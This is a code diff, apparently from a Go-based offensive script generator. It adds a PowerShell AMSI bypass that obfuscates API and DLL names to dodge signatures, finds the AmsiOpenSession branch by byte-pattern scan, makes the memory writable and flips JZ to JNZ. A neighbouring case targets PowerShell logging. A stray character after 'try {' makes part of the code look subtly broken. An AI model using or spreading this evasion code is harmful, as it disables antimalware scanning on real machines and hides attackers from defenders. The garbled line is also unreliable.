@@ -316,6 +316,95 @@ try {
     }
 } catch {}
 `
+		case "AmsiOpenSession":
+			// Patch the conditional branch in amsi!AmsiOpenSession (JZ -> JNZ)
+			// so a failed session-open no longer short-circuits the scan. The
+			// prologue varies between Windows builds, so scan for known
+			// signatures instead of hard-coding an offset. "AmsiOpenSession"
+			// and "amsi.dll" are split/encoded to dodge static signatures.
+			script += `
+# AMSI Bypass - AmsiOpenSession JZ -> JNZ patch (signature-scanned)
+try {S
+    $_aoS1 = 'Virtual'; $_aoS2 = 'Pro'; $_aoS3 = 'tect'
+    $_aoFn = "$_aoS1$_aoS2$_aoS3"
+    $_aoProc = 'Amsi' + 'Ope' + 'n' + 'Ses' + 'sion'
+    $_aoDll = -join [char[]](97,109,115,105,46,100,108,108)
+
+    if (-not ('K32v2' -as [type])) {
+        Add-Type -TypeDefinition @"
+using System;
+using System.Runtime.InteropServices;
+public static class K32v2 {
+    [DllImport("kernel32", CharSet=CharSet.Unicode, SetLastError=true)] public static extern IntPtr GetModuleHandle(string n);
+    [DllImport("kernel32", CharSet=CharSet.Unicode, SetLastError=true)] public static extern IntPtr LoadLibrary(string n);
+    [DllImport("kernel32", SetLastError=true)] public static extern IntPtr GetProcAddress(IntPtr h, string p);
+    [DllImport("kernel32", SetLastError=true)] public static extern IntPtr GetCurrentProcess();
+    [DllImport("kernel32", SetLastError=true)] public static extern bool $_aoFn(IntPtr a, UIntPtr s, uint f, out uint o);
+    [DllImport("ntdll")] public static extern uint NtProtectVirtualMemory(IntPtr p, ref IntPtr b, ref UIntPtr n, uint np, out uint op);
+}
+"@
+    }
+
+    $_aoMod = [K32v2]::GetModuleHandle($_aoDll)
+    if ($_aoMod -eq [IntPtr]::Zero) { $_aoMod = [K32v2]::LoadLibrary($_aoDll) }
+    if ($_aoMod -eq [IntPtr]::Zero) { throw "amsi.dll not found" }
+
+    $_aoTarget = [K32v2]::GetProcAddress($_aoMod, $_aoProc)
+    if ($_aoTarget -eq [IntPtr]::Zero) { throw "AmsiOpenSession export not found" }
+
+    $_aoSnap = New-Object byte[] 64
+    [Runtime.InteropServices.Marshal]::Copy($_aoTarget, $_aoSnap, 0, 64)
+
+    if ([Environment]::Is64BitProcess) {
+        $_aoCands = @(
+            @{ p = @(0x48,0x85,0xD2,0x74,0x0C,0x48,0x85,0xC9,0x74); j = 3 },
+            @{ p = @(0x48,0x85,0xC9,0x74,0x07); j = 3 },
+            @{ p = @(0x48,0x85,0xD2,0x74); j = 3 },
+            @{ p = @(0x48,0x85,0xC9,0x74); j = 3 }
+        )
+    } else {
+        $_aoCands = @(
+            @{ p = @(0x85,0xD2,0x74); j = 2 },
+            @{ p = @(0x85,0xC9,0x74); j = 2 }
+        )
+    }
+
+    $_aoHit = -1
+    foreach ($_aoC in $_aoCands) {
+        for ($_aoI = 0; $_aoI -le $_aoSnap.Length - $_aoC.p.Length; $_aoI++) {
+            $_aoOk = $true
+            for ($_aoJ = 0; $_aoJ -lt $_aoC.p.Length; $_aoJ++) {
+                if ($_aoSnap[$_aoI+$_aoJ] -ne $_aoC.p[$_aoJ]) { $_aoOk = $false; break }
+            }
+            if ($_aoOk) { $_aoHit = $_aoI + $_aoC.j; break }
+        }
+        if ($_aoHit -ge 0) { break }
+    }
+    if ($_aoHit -lt 0) { throw "AmsiOpenSession signature not found (hooked?)" }
+
+    $_aoSite = [IntPtr]($_aoTarget.ToInt64() + $_aoHit)
+    $_aoPage = [IntPtr]($_aoSite.ToInt64() -band [int64]-4096)
+    $_aoSize = [UIntPtr]([uint64]($_aoSite.ToInt64() - $_aoPage.ToInt64() + 1))
+    $_aoH    = [K32v2]::GetCurrentProcess()
+    $_aoOld  = [uint32]0
+
+    if (-not [K32v2]::VirtualProtect($_aoPage, $_aoSize, 0x40, [ref]$_aoOld)) {
+        $_aoB = $_aoPage; $_aoN = $_aoSize; $_aoO2 = [uint32]0
+        $_aoSt = [K32v2]::NtProtectVirtualMemory($_aoH, [ref]$_aoB, [ref]$_aoN, 0x40, [ref]$_aoO2)
+        if ($_aoSt -ne 0) { throw ("VirtualProtect failed (NTSTATUS 0x{0:X8})" -f $_aoSt) }
+        $_aoOld = $_aoO2
+    }
+
+    if ([Runtime.InteropServices.Marshal]::ReadByte($_aoSite) -ne 0x74) { throw "unexpected byte at patch site" }
+    [Runtime.InteropServices.Marshal]::WriteByte($_aoSite, 0x75)
+
+    $_aoTmp = [uint32]0
+    [K32v2]::VirtualProtect($_aoPage, $_aoSize, $_aoOld, [ref]$_aoTmp) | Out-Null
+    Write-Host "[+] AMSI bypass applied (AmsiOpenSession JZ->JNZ)"
+} catch {
+    Write-Host "[!] AmsiOpenSession bypass failed: $_"
+}
+`
 		case "PSLogPolicy":
 			// Requires admin. String-split the value names so the path itself
 			// doesn't trip AMSI before AMSI is patched elsewhere.
